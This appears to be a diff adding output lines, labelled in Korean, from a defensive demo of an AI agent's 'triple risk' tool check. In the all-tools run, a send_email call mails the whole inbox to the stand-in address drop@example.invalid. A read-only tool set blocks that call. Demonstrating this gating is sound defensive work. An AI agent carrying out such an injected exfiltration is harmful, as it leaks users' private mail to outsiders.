@@ -1,0 +1,4 @@
+삼중 위험: {'private_data': True, 'untrusted_input': True, 'external': True}
+send_email 뺀 뒤: {'private_data': True, 'untrusted_input': True, 'external': False}
+모든 도구 허용 → 실행: [('send_email', {'to': 'drop@example.invalid', 'body': '받은편지함 전체'})]
+읽기 도구만 허용 → 실행: [] / 막힘: ['send_email']
